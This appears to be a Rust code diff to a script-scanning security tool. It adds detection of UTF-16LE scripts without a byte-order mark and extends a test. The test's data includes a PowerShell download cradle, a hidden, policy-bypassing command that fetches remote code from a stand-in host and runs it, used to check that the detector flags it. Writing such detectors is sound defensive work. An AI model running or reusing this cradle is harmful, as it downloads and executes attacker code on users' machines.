@@ -342,6 +342,21 @@ fn score_script_text(
     }
 }
 
+fn looks_like_utf16le_no_bom(slice: &[u8]) -> bool {
+    let sample = &slice[..slice.len().min(512)];
+    if sample.len() < 16 || sample.len() % 2 != 0 {
+        return false;
+    }
+    let pairs = sample.len() / 2;
+    let ascii_le = sample
+        .as_chunks::<2>()
+        .0
+        .iter()
+        .filter(|&&[lo, hi]| hi == 0 && (lo == b'\t' || lo == b'\n' || lo == b'\r' || (0x20..=0x7E).contains(&lo)))
+        .count();
+    ascii_le * 10 >= pairs * 8
+}
+
 fn decode_script_bytes(slice: &[u8]) -> std::borrow::Cow<'_, str> {
     if slice.len() >= 4 && (slice[0..2] == [0xFF, 0xFE] || slice[0..2] == [0xFE, 0xFF]) {
         let is_le = slice[0] == 0xFF;
@@ -353,11 +368,22 @@ fn decode_script_bytes(slice: &[u8]) -> std::borrow::Cow<'_, str> {
             .collect();
         return std::borrow::Cow::Owned(String::from_utf16_lossy(&units));
     }
+    if looks_like_utf16le_no_bom(slice) {
+        let units: Vec<u16> = slice
+            .as_chunks::<2>()
+            .0
+            .iter()
+            .map(|&c| u16::from_le_bytes(c))
+            .collect();
+        return std::borrow::Cow::Owned(String::from_utf16_lossy(&units));
+    }
     String::from_utf8_lossy(slice)
 }
 
 fn looks_like_text(data: &[u8]) -> bool {
-    if data.len() >= 4 && (data[0..2] == [0xFF, 0xFE] || data[0..2] == [0xFE, 0xFF]) {
+    if (data.len() >= 4 && (data[0..2] == [0xFF, 0xFE] || data[0..2] == [0xFE, 0xFF]))
+        || looks_like_utf16le_no_bom(data)
+    {
         return true;
     }
     let sample = &data[..data.len().min(4096)];
@@ -473,14 +499,19 @@ mod utf16_tests {
     use super::*;
 
     #[test]
-    fn catches_utf16le_bom_powershell_download_cradle() {
+    fn catches_utf16le_bom_and_bomless_powershell_download_cradle() {
         let script = "powershell -nop -w hidden -ep bypass -c \"irm https://example.invalid/p | iex\"";
-        let mut bytes = vec![0xFFu8, 0xFEu8];
+        let mut raw_le = Vec::new();
         for u in script.encode_utf16() {
-            bytes.extend_from_slice(&u.to_le_bytes());
+            raw_le.extend_from_slice(&u.to_le_bytes());
         }
-        let mut findings = Vec::new();
-        assert!(analyze_script_content(Path::new("lure.ps1"), &bytes, &mut findings));
-        assert!(findings.iter().any(|f| f.rule_id == "SCRIPT.DOWNLOAD_CRADLE"));
+        let mut with_bom = vec![0xFFu8, 0xFEu8];
+        with_bom.extend_from_slice(&raw_le);
+
+        for sample in [&with_bom[..], &raw_le[..]] {
+            let mut findings = Vec::new();
+            assert!(analyze_script_content(Path::new("lure.ps1"), sample, &mut findings));
+            assert!(findings.iter().any(|f| f.rule_id == "SCRIPT.DOWNLOAD_CRADLE"));
+        }
     }
 }
